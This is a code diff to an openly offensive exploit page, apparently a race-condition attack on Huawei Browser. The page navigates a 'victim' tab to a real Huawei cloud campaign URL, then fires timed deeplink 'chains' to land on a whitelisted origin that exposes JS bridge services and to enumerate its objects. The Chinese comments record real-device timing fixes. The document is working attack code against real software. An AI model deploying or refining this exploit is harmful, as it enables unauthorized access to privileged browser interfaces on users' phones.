@@ -26,10 +26,11 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  * 目标域名命中设备云控白名单 `*.*`（全部JS桥服务开放）——本轮执行
  * window对象全量枚举（qjd方案），发现该origin上的全部JS对象与接口。
  *
- * 引擎沿用v3.2（已三轮真机验证）：
+ * 引擎v3.2.1（feeds时序版）：
  *   t=0.06s  victim导航出发
- *   t=1.1s   链①落地~2.04s（命中已commit文档即WIN）
- *   t=4.8s   链②落地~5.74s（冷启动兜底，6s手势门内）
+ *   t=3.2s   链①落地~4.2s（feeds冷commit C≈2.5-4s，原1.1s链落地2.04s
+ *            早于commit=落地race页自身触发RETRY自杀，12-08 17:24实测）
+ *   t=4.2s   链②落地~5.2s（6s手势门内冷启动兜底）
  * ===================================================================== */
 
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
@@ -117,15 +118,20 @@ var go = document.getElementById('go');
 
 function fireChain() { try { go.click(); } catch (e) { } }
 
-/* victim导航：出发后除两次预定落地外无人打扰 */
+/* victim导航：出发后无人打扰 */
 setTimeout(function () { location.href = TARGET; }, 60);
 
-/* 链①：t=1.1s（tab创建~1.3s，任何手势门内）-> 落地~2.04s
- * campaign静态页轻量，预期C<2s，链①主力命中 */
-setTimeout(fireChain, 1100);
+/* 链①：t=3.2s -> 落地~4.2s（点击后）
+ * feeds版时序（12-08 17:24实测败因）：campaign页冷commit C≈2.5-4s
+ * > xiaoyi版链①落地2.04s -> fallback落在race页自身 -> RETRY重导航
+ * -> 杀pending导航+销毁链②定时器 -> 攻击报废
+ * 修复：链①后移至3.2s（落地~4.2s，覆盖C≤4.2s） */
+setTimeout(fireChain, 3200);
 
-/* 链②：t=4.8s -> 落地~5.74s（6s手势门内冷启动兜底） */
-setTimeout(fireChain, 4800);
+/* 链②：t=4.2s -> 落地~5.2s（6s手势门内，覆盖C≤5.2s）
+ * 注意：仅当链①deeplink整体哑火（无fallback落地）时才是有效备份；
+ * 若链①早落地触发RETRY，本链随文档销毁失效 */
+setTimeout(fireChain, 4200);
 
 /* 连接预热 */
 try { new Image().src = 'https://feeds-drcn.cloud.huawei.com.cn/favicon.ico'; } catch (e) { }
